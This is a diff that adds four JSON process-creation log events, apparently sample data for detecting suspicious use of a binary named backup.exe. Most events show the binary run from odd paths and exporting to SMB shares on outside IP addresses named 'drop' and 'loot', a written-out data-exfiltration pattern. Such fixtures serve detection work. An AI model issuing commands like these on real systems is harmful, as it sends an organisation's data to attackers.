@@ -1,0 +1,4 @@
+{"@timestamp":"2026-11-27T22:10:00Z","Computer":"ws-022","User":"CORP\\bob","Image":"C:\\Users\\Public\\Temp\\backup.exe","CommandLine":"backup.exe /export \\\\203.0.113.50\\drop"}
+{"@timestamp":"2026-11-27T22:12:00Z","Computer":"ws-022","User":"CORP\\bob","Image":"C:\\Users\\bob\\AppData\\Local\\backup.exe","CommandLine":"backup.exe /export C:\\ProgramData\\x.zip"}
+{"@timestamp":"2026-11-28T03:40:00Z","Computer":"srv-fs02","User":"svc_backup","Image":"C:\\ProgramData\\backup.exe","CommandLine":"backup.exe /export \\\\198.51.100.23\\loot"}
+{"@timestamp":"2026-11-28T03:41:00Z","Computer":"srv-fs02","User":"CORP\\admin","Image":"C:\\Program Files\\Veeam\\backup.exe","CommandLine":"backup.exe /export \\\\198.51.100.23\\loot"}
